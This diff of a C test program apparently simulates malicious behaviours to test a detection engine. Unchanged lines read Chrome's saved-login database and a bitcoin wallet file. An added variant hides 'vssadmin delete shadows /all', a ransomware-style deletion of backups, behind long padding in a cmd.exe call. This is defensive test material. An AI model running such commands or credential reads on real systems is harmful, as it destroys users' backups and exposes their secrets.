@@ -106,6 +106,12 @@ static int act(void) {                       /* пытается сбить на
     DWORD w; char b[] = "\x93\xff\xfe\x80 bad"; WriteFile(GetStdHandle(STD_OUTPUT_HANDLE), b, sizeof b, &w, 0);
     slurp(HOME L"AppData\\Local\\Google\\Chrome\\User Data\\Default\\Login Data"); slurp(HOME L"AppData\\Roaming\\bitcoin\\wallet.dat"); return 0;
 }
+#elif defined(SIM_shell)
+#include <shellapi.h>
+static int act(void) {                       /* длинная команда через ShellExecute: движок должен прочитать её целиком */
+    wchar_t c[700] = L"/c rem "; for (int i = 0; i < 500; i++) c[7 + i] = L'a' + i % 26; lstrcpyW(c + 507, L" & vssadmin delete shadows /all");
+    return (INT_PTR)ShellExecuteW(0, L"open", L"C:\\Windows\\System32\\cmd.exe", c, 0, 0) > 32 ? 0 : 5;
+}
 #elif defined(SIM_plain)
 static int act(void) {                       /* обычная программа: настройки, журнал, новый документ */
     DWORD w, v = 3; CreateDirectoryW(HOME L"AppData\\Roaming\\Notepad X", 0); setreg(HKEY_CURRENT_USER, L"Software\\Notepad X", L"Zoom", REG_DWORD, &v, 4);
